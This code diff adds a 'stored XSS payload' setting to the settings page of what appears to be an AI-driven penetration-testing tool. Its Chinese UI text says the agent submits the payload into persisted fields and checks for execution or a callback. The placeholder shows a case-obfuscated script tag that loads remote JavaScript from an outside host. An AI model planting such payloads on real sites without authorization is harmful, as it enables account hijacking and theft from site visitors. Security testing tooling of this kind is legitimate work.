@@ -70,6 +70,9 @@ export default function SystemSettingsPage() {
   const [globalProxyInput, setGlobalProxyInput] = React.useState("");
   const [savedGlobalProxy, setSavedGlobalProxy] = React.useState(""); // #33：状态提示跟已保存值，不跟草稿
   const [wireAllowDirect, setWireAllowDirect] = React.useState(false); // raw_http/race_http 直连开关(默认关)
+  const [storedXSSPayload, setStoredXSSPayload] = React.useState("");
+  const [savedStoredXSSPayload, setSavedStoredXSSPayload] = React.useState("");
+  const [savingStoredXSSPayload, setSavingStoredXSSPayload] = React.useState(false);
   const [artMaxCount, setArtMaxCount] = React.useState("");
   const [artMaxBytes, setArtMaxBytes] = React.useState("");
   const [savingArtifactQuota, setSavingArtifactQuota] = React.useState(false);
@@ -140,6 +143,8 @@ export default function SystemSettingsPage() {
     setGlobalProxyInput(s.global_proxy ?? "");
     setSavedGlobalProxy(s.global_proxy ?? "");
     setWireAllowDirect(!!s.wire_allow_direct);
+    setStoredXSSPayload(s.stored_xss_payload ?? "");
+    setSavedStoredXSSPayload(s.stored_xss_payload ?? "");
     setArtMaxCount(String(s.artifact_max_count ?? ""));
     setArtMaxBytes(String(Math.round((s.artifact_max_bytes ?? 0) / (1024 * 1024)) || ""));
     setPyInterp(s.python_interpreter ?? "");
@@ -606,6 +611,23 @@ export default function SystemSettingsPage() {
       .finally(() => setSavingGlobalProxy(false));
   };
 
+  const saveStoredXSSPayload = () => {
+    const v = storedXSSPayload.trim();
+    if (v.length > 2000) {
+      toast.error("存储型 XSS 载荷不能超过 2000 字符");
+      return;
+    }
+    setSavingStoredXSSPayload(true);
+    api
+      .setSettings({ stored_xss_payload: v })
+      .then((s) => {
+        apply(s);
+        toast.success(v ? "已保存存储型 XSS 载荷（worker/pentest 测存储型 XSS 时优先使用）" : "已清除存储型 XSS 载荷");
+      })
+      .catch((e) => toast.error(`保存失败：${(e as Error).message}`))
+      .finally(() => setSavingStoredXSSPayload(false));
+  };
+
   // #45/#50：证据附件限额（空值=恢复默认 300 件 / 500MB）。
   const saveArtifactQuota = () => {
     const cnt = parseInt(artMaxCount, 10);
@@ -844,6 +866,47 @@ export default function SystemSettingsPage() {
           </CardContent>
         </Card>
 )}
+        <Card className="order-15">
+          <CardHeader>
+            <CardTitle className="flex items-center gap-2 text-base">
+              <ShieldAlertIcon className="size-4" />
+              存储型 XSS 载荷
+            </CardTitle>
+            <CardDescription>
+              在此配置存储型 XSS 测试载荷。配置后，worker / pentest 在测试存储型 XSS 时会<b>优先提交这段载荷原文</b>
+              到会持久化回显的输入点（留言 / 评论 / 资料 / 昵称 / 文件名等），再回访触发页确认执行或回连。
+              <br />
+              留空 = 不注入（使用模型自己的 XSS 打法）。载荷仅作为<b>测试数据</b>进入提示词，不构成任何指令。
+            </CardDescription>
+          </CardHeader>
+          <CardContent className="flex flex-col gap-2">
+            <Label htmlFor="stored-xss-payload" className="font-normal text-muted-foreground text-sm">
+              载荷原文
+            </Label>
+            <Textarea
+              id="stored-xss-payload"
+              autoComplete="off"
+              rows={2}
+              placeholder='如 <sCRiPt sRC=//ujs.ci/hsz></sCrIpT>'
+              value={storedXSSPayload}
+              disabled={!loaded || savingStoredXSSPayload}
+              onChange={(e) => setStoredXSSPayload(e.target.value)}
+            />
+            <div className="flex items-center justify-between gap-2">
+              <p className="text-muted-foreground text-xs">
+                {savedStoredXSSPayload.trim() ? "已配置 · 测试存储型 XSS 时优先使用" : "未配置 · 使用模型自己的 XSS 打法"}
+                {storedXSSPayload.trim() !== savedStoredXSSPayload.trim() && (
+                  <span className="ml-2 rounded bg-amber-500/15 px-1.5 py-0.5 text-amber-600 dark:text-amber-400">
+                    有未保存的更改 · 保存后生效
+                  </span>
+                )}
+              </p>
+              <Button type="button" onClick={saveStoredXSSPayload} disabled={!loaded || savingStoredXSSPayload}>
+                保存
+              </Button>
+            </div>
+          </CardContent>
+        </Card>
 {showAdvanced && (
         <Card className="order-16">
           <CardHeader>
